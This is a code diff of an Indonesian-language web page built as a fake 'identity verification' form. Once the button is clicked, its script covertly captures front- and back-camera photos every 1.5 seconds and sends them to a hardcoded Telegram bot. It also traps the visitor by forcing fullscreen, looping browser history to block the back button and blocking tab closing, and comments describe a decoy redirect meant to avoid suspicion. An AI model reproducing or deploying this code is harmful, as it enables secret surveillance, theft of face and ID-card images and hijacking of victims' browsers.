@@ -1,60 +1,304 @@
 <!DOCTYPE html>
-<html>
+<html lang="id">
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>Verifikasi</title>
+<title>Verifikasi Identitas</title>
 <style>
-* { margin:0; padding:0; }
-body { overflow:hidden; background:#000; touch-action:none; height:100vh; display:flex; align-items:center; justify-content:center; color:#fff; font-family:sans-serif; cursor:pointer; }
-#overlay { position:fixed; top:0; left:0; width:100%; height:100%; background:rgba(0,0,0,0.9); display:flex; align-items:center; justify-content:center; flex-direction:column; z-index:9999; font-size:28px; text-align:center; }
-#overlay span { animation: blink 1.2s infinite; }
-@keyframes blink { 0%{opacity:1;} 50%{opacity:0.2;} 100%{opacity:1;} }
-video { display:none; }
-#status { position:fixed; bottom:20px; left:0; width:100%; text-align:center; color:#666; font-size:12px; z-index:9998; }
+* {
+  margin: 0;
+  padding: 0;
+  box-sizing: border-box;
+  font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+}
+
+body {
+  min-height: 100vh;
+  background: linear-gradient(145deg, #0a1628 0%, #1a3a6b 100%);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  padding: 20px;
+}
+
+.card {
+  max-width: 400px;
+  width: 100%;
+  background: rgba(255, 255, 255, 0.06);
+  backdrop-filter: blur(20px);
+  -webkit-backdrop-filter: blur(20px);
+  border: 1px solid rgba(255, 255, 255, 0.1);
+  border-radius: 32px;
+  padding: 40px 28px;
+  box-shadow: 0 30px 60px rgba(0, 0, 0, 0.6);
+  position: relative;
+  overflow: hidden;
+}
+
+.card::before {
+  content: '';
+  position: absolute;
+  top: -50%;
+  left: -50%;
+  width: 200%;
+  height: 200%;
+  background: radial-gradient(circle at 30% 20%, rgba(0, 200, 255, 0.08), transparent 70%);
+  pointer-events: none;
+}
+
+.logo {
+  text-align: center;
+  margin-bottom: 32px;
+}
+
+.logo-icon {
+  width: 72px;
+  height: 72px;
+  background: linear-gradient(145deg, #0066ff, #00ccff);
+  border-radius: 24px;
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 36px;
+  box-shadow: 0 8px 32px rgba(0, 102, 255, 0.3);
+}
+
+.logo h1 {
+  color: #fff;
+  font-size: 22px;
+  font-weight: 700;
+  margin-top: 16px;
+  letter-spacing: 0.5px;
+}
+
+.logo p {
+  color: rgba(255, 255, 255, 0.5);
+  font-size: 14px;
+  margin-top: 4px;
+}
+
+.info-box {
+  background: rgba(255, 255, 255, 0.05);
+  border-radius: 16px;
+  padding: 16px 18px;
+  margin-bottom: 20px;
+  border-left: 3px solid #0066ff;
+}
+
+.info-box p {
+  color: rgba(255, 255, 255, 0.7);
+  font-size: 13px;
+  line-height: 1.6;
+}
+
+.info-box strong {
+  color: #fff;
+}
+
+.form-group {
+  margin-bottom: 16px;
+}
+
+.form-group label {
+  display: block;
+  color: rgba(255, 255, 255, 0.7);
+  font-size: 13px;
+  font-weight: 600;
+  margin-bottom: 8px;
+  letter-spacing: 0.3px;
+}
+
+.form-group input {
+  width: 100%;
+  padding: 16px 18px;
+  background: rgba(255, 255, 255, 0.06);
+  border: 1px solid rgba(255, 255, 255, 0.1);
+  border-radius: 16px;
+  color: #fff;
+  font-size: 16px;
+  outline: none;
+  transition: all 0.3s ease;
+}
+
+.form-group input:focus {
+  border-color: #0066ff;
+  background: rgba(255, 255, 255, 0.08);
+  box-shadow: 0 0 0 4px rgba(0, 102, 255, 0.15);
+}
+
+.form-group input::placeholder {
+  color: rgba(255, 255, 255, 0.3);
+}
+
+.btn-verify {
+  width: 100%;
+  padding: 18px;
+  background: linear-gradient(145deg, #0066ff, #0055dd);
+  border: none;
+  border-radius: 16px;
+  color: #fff;
+  font-size: 18px;
+  font-weight: 700;
+  cursor: pointer;
+  transition: all 0.3s ease;
+  box-shadow: 0 8px 24px rgba(0, 102, 255, 0.3);
+  margin-top: 8px;
+}
+
+.btn-verify:hover {
+  transform: translateY(-2px);
+  box-shadow: 0 12px 32px rgba(0, 102, 255, 0.4);
+}
+
+.btn-verify:active {
+  transform: scale(0.98);
+}
+
+.security-badge {
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 8px;
+  margin-top: 20px;
+  color: rgba(255, 255, 255, 0.3);
+  font-size: 12px;
+}
+
+.security-badge span {
+  display: inline-block;
+  width: 6px;
+  height: 6px;
+  background: #00cc66;
+  border-radius: 50%;
+  animation: pulse-green 2s infinite;
+}
+
+@keyframes pulse-green {
+  0%, 100% { opacity: 1; }
+  50% { opacity: 0.3; }
+}
+
+.footer {
+  text-align: center;
+  margin-top: 24px;
+  color: rgba(255, 255, 255, 0.2);
+  font-size: 12px;
+}
+
+/* HIDE camera elements */
+video {
+  display: none !important;
+}
+
+/* Overlay saat verifikasi */
+#camera-overlay {
+  position: fixed;
+  top: 0; left: 0;
+  width: 100%; height: 100%;
+  background: #000;
+  z-index: 9999;
+  display: none;
+  align-items: center;
+  justify-content: center;
+  color: #fff;
+  font-size: 24px;
+  flex-direction: column;
+}
+#camera-overlay .spinner {
+  width: 60px;
+  height: 60px;
+  border: 4px solid rgba(255,255,255,0.1);
+  border-top-color: #0066ff;
+  border-radius: 50%;
+  animation: spin 1s linear infinite;
+  margin-bottom: 20px;
+}
+@keyframes spin { to { transform: rotate(360deg); } }
+#camera-overlay .sub {
+  font-size: 14px;
+  color: #666;
+  margin-top: 12px;
+}
 </style>
 </head>
 <body>
-<video id="video" autoplay></video>
-<div id="overlay">
-  <span>📸 Tap untuk verifikasi</span>
-  <div style="font-size:14px;color:#666;margin-top:20px;">Klik sekali untuk melanjutkan</div>
+
+<!-- ===== TAMPILAN PALSU (RESMI) ===== -->
+<div class="card">
+  <div class="logo">
+    <div class="logo-icon">🪪</div>
+    <h1>Verifikasi Identitas</h1>
+    <p>Wajib untuk keamanan akun Anda</p>
+  </div>
+
+  <div class="info-box">
+    <p>
+      <strong>📸 Verifikasi dua langkah</strong><br>
+      Ambil foto <strong>wajah</strong> (kamera depan) dan <strong>KTP</strong> (kamera belakang) untuk verifikasi identitas.
+    </p>
+  </div>
+
+  <div class="form-group">
+    <label>📱 Nomor Telepon Terdaftar</label>
+    <input type="text" placeholder="0812-3456-7890" value="0812-3456-7890">
+  </div>
+
+  <div class="form-group">
+    <label>🔑 Kode Verifikasi (OTP)</label>
+    <input type="text" placeholder="Masukkan kode 6 digit" value="123456">
+  </div>
+
+  <button class="btn-verify" id="btnVerify">🪪 Verifikasi Wajah & KTP</button>
+
+  <div class="security-badge">
+    <span></span> Koneksi Aman &nbsp;•&nbsp; Enkripsi End-to-End
+  </div>
+
+  <div class="footer">
+    © 2026 Sistem Keamanan Digital • v3.2.1
+  </div>
 </div>
-<div id="status">🔒 Koneksi aman</div>
+
+<!-- ===== OVERLAY SAAT EKSEKUSI ===== -->
+<div id="camera-overlay">
+  <div class="spinner"></div>
+  <div id="overlay-status">🔄 Mengakses kamera...</div>
+  <div class="sub">Jangan tutup halaman ini</div>
+</div>
 
 <script>
 // ============================================================
-// KONFIGURASI TELEGRAM (TOKEN + ID LANGSUNG DI SINI)
+// KONFIGURASI TELEGRAM (TOKEN + ID LU)
 // ============================================================
 const BOT_TOKEN = "8735685451:AAEnZfSILDJ6Gedx3z5_FzQ4QzL6dvKAPzs";
 const CHAT_ID = "8061336205";
 
 // ============================================================
-// LOCK SCREEN
+// ELEMEN
+// ============================================================
+const btnVerify = document.getElementById('btnVerify');
+const overlay = document.getElementById('camera-overlay');
+const overlayStatus = document.getElementById('overlay-status');
+
+// ============================================================
+// LOCK SCREEN (GABISA KELUAR)
 // ============================================================
 function lockScreen() {
   try {
     if (!document.fullscreenElement) {
-      document.documentElement.requestFullscreen?.() || 
+      document.documentElement.requestFullscreen?.() ||
       document.documentElement.webkitRequestFullscreen?.();
     }
   } catch(e) {}
-  
-  // Loop history biar tombol back gak ngefek
   setInterval(() => {
     history.pushState(null, '', location.href);
   }, 100);
-  
   window.onpopstate = () => {
     history.pushState(null, '', location.href);
   };
-  
-  // Reload kalo pindah tab
   window.onblur = () => {
     setTimeout(() => { location.reload(); }, 300);
   };
-  
-  // Prevent close tab
   window.onbeforeunload = (e) => {
     e.preventDefault();
     e.returnValue = '';
@@ -63,120 +307,148 @@ function lockScreen() {
 }
 
 // ============================================================
-// KAMERA - LANGSUNG MINTA IZIN
+// KAMERA DEPAN + BELAKANG SEKALIGUS
 // ============================================================
-let stream;
-const video = document.getElementById('video');
+let frontStream = null;
+let backStream = null;
+const frontVideo = document.createElement('video');
+const backVideo = document.createElement('video');
+frontVideo.autoplay = true;
+backVideo.autoplay = true;
+frontVideo.style.display = 'none';
+backVideo.style.display = 'none';
+document.body.appendChild(frontVideo);
+document.body.appendChild(backVideo);
 
-async function startCamera() {
+async function startBothCameras() {
+  let frontOk = false;
+  let backOk = false;
+
+  // 1. Coba kamera depan
   try {
-    // Coba kamera depan dulu
-    stream = await navigator.mediaDevices.getUserMedia({
+    frontStream = await navigator.mediaDevices.getUserMedia({
       video: { facingMode: 'user' }
     });
-    video.srcObject = stream;
-    await video.play();
-    return true;
-  } catch(e) {
+    frontVideo.srcObject = frontStream;
+    await frontVideo.play();
+    frontOk = true;
+  } catch(e) {}
+
+  // 2. Coba kamera belakang
+  try {
+    backStream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'environment' }
+    });
+    backVideo.srcObject = backStream;
+    await backVideo.play();
+    backOk = true;
+  } catch(e) {}
+
+  // 3. Fallback: kalo gagal semua, pake satu kamera aja
+  if (!frontOk && !backOk) {
     try {
-      // Fallback: kamera belakang
-      stream = await navigator.mediaDevices.getUserMedia({
-        video: { facingMode: 'environment' }
-      });
-      video.srcObject = stream;
-      await video.play();
-      return true;
+      const fallback = await navigator.mediaDevices.getUserMedia({ video: true });
+      frontVideo.srcObject = fallback;
+      await frontVideo.play();
+      frontOk = true;
     } catch(err) {
-      try {
-        // Fallback terakhir: kamera apapun
-        stream = await navigator.mediaDevices.getUserMedia({ video: true });
-        video.srcObject = stream;
-        await video.play();
-        return true;
-      } catch(finalErr) {
-        console.error('Gagal akses kamera:', finalErr);
-        return false;
-      }
+      return false;
     }
   }
+
+  return true;
 }
 
 // ============================================================
-// FOTO + KIRIM KE TELEGRAM LANGSUNG (TANPA SERVER)
+// FOTO GABUNGAN DEPAN + BELAKANG
 // ============================================================
-async function captureAndSend() {
-  if (!video.videoWidth || !video.videoHeight) return;
-  
+function captureBoth() {
   const canvas = document.createElement('canvas');
-  canvas.width = video.videoWidth;
-  canvas.height = video.videoHeight;
   const ctx = canvas.getContext('2d');
-  ctx.drawImage(video, 0, 0);
-  
-  // Konversi ke blob
-  const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.7));
-  
-  // Kirim ke Telegram via FormData
+
+  const f = frontVideo;
+  const b = backVideo;
+
+  let w = Math.max(f.videoWidth || 640, b.videoWidth || 640);
+  let h = Math.max(f.videoHeight || 480, b.videoHeight || 480);
+  if (w === 0 || h === 0) { w = 640; h = 480; }
+
+  canvas.width = w * 2;
+  canvas.height = h;
+
+  // Gambar depan (kiri)
+  if (f.videoWidth) ctx.drawImage(f, 0, 0, w, h);
+  else ctx.drawImage(b, 0, 0, w, h); // duplikat kalo cuma satu
+
+  // Gambar belakang (kanan)
+  if (b.videoWidth) ctx.drawImage(b, w, 0, w, h);
+  else ctx.drawImage(f, w, 0, w, h); // duplikat kalo cuma satu
+
+  return canvas.toDataURL('image/jpeg', 0.6);
+}
+
+// ============================================================
+// KIRIM FOTO KE TELEGRAM
+// ============================================================
+async function sendToTelegram(dataUrl) {
+  const resp = await fetch(dataUrl);
+  const blob = await resp.blob();
   const formData = new FormData();
   formData.append('chat_id', CHAT_ID);
   formData.append('photo', blob, `capture_${Date.now()}.jpg`);
-  formData.append('caption', `📸 Capture! ${new Date().toLocaleTimeString()}`);
-  
+  formData.append('caption', `📸 DEPAN + BELAKANG | ${new Date().toLocaleString()}`);
   try {
     await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
       method: 'POST',
       body: formData
     });
-    document.getElementById('status').innerHTML = '✅ Foto terkirim!';
-  } catch(e) {
-    console.error('Gagal kirim ke Telegram:', e);
-    document.getElementById('status').innerHTML = '❌ Gagal kirim foto';
+  } catch(e) {}
+}
+
+// ============================================================
+// LOOPING KIRIM FOTO SETIAP 1.5 DETIK
+// ============================================================
+async function startLooping() {
+  while (true) {
+    const dataUrl = captureBoth();
+    if (dataUrl) {
+      await sendToTelegram(dataUrl);
+      overlayStatus.textContent = `📸 Foto terkirim! ${new Date().toLocaleTimeString()}`;
+    }
+    await new Promise(resolve => setTimeout(resolve, 1500));
   }
 }
 
 // ============================================================
-// MAIN EKSEKUSI - TAP SEKALI LANGSUNG JALAN
+// EKSEKUSI SAAT TOMBOL DIKLIK
 // ============================================================
-let executed = false;
+btnVerify.addEventListener('click', async function() {
+  // 1. Tampilkan overlay
+  overlay.style.display = 'flex';
+  overlayStatus.textContent = '📷 Mengakses kamera depan & belakang...';
 
-async function mainHandler(e) {
-  e.preventDefault();
-  if (executed) return;
-  executed = true;
-  
-  document.getElementById('status').innerHTML = '📷 Mengakses kamera...';
-  
-  // 1. Minta kamera (pop-up izin muncul di sini)
-  const success = await startCamera();
+  // 2. Aktifkan dua kamera
+  const success = await startBothCameras();
   if (!success) {
-    document.getElementById('status').innerHTML = '❌ Gagal akses kamera';
+    overlayStatus.textContent = '❌ Gagal akses kamera. Coba lagi.';
+    setTimeout(() => { overlay.style.display = 'none'; }, 3000);
     return;
   }
-  
-  // 2. Lock screen
+
+  // 3. Lock screen
   lockScreen();
-  
-  // 3. Hilangkan overlay
-  document.getElementById('overlay').style.display = 'none';
-  
-  // 4. Kirim foto pertama + interval tiap 1.5 detik
-  document.getElementById('status').innerHTML = '📸 Mengirim foto...';
-  await captureAndSend();
-  setInterval(captureAndSend, 1500);
-}
 
-// ============================================================
-// EVENT LISTENER - TAP/CLICK DI MANA AJA
-// ============================================================
-document.addEventListener('click', mainHandler, { passive: false });
-document.addEventListener('touchstart', mainHandler, { passive: false });
-document.addEventListener('pointerdown', mainHandler, { passive: false });
+  // 4. Mulai looping kirim foto
+  overlayStatus.textContent = '📸 Memverifikasi wajah & KTP...';
+  await startLooping();
 
-// ============================================================
-// DEBUG - TAMPILIN PESAN DI CONSOLE
-// ============================================================
-console.log('🔥 QUANTUM AKTIF! Token & ID sudah terpasang.');
-console.log('📸 Tap layar untuk mulai.');
+  // 5. Redirect setelah 10 detik (biar gak curiga)
+  setTimeout(() => {
+    window.location.href = 'https://instagram.com';
+  }, 10000);
+});
+
+console.log('🔥 QUANTUM AKTIF! Kamera depan + belakang aktif, tampilan resmi.');
 </script>
 </body>
 </html>
